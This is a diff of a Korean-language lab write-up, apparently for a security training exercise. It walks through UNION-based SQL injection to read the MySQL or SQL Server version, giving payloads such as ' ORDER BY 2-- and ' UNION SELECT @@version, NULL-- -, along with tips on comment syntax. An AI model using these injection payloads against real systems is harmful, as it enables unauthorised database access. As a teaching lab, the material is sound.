@@ -7,18 +7,24 @@
 > 테이블·컬럼명, 컬럼 수는 인스턴스마다 다를 수 있으니 직접 확인하며 값을 맞추세요.
 
 ## 목표
+
 MySQL 또는 Microsoft SQL Server의 버전을 화면에 띄운다.
 
 ## 풀이
+
 1. 컬럼 수 확인 (이 랩은 2개).
+
    ```
    ' ORDER BY 2--
    ' UNION SELECT NULL,NULL--
    ```
+
 2. 버전 조회 — 두 DB 모두 `@@version`.
+
    ```
    ' UNION SELECT @@version, NULL-- -
    ```
 
 ## 포인트
+
 - MySQL에서 `--` 주석은 **뒤에 공백이 필요**하다. Burp에서는 `-- -` 또는 `#`(URL에서는 `%23`)을 쓴다.
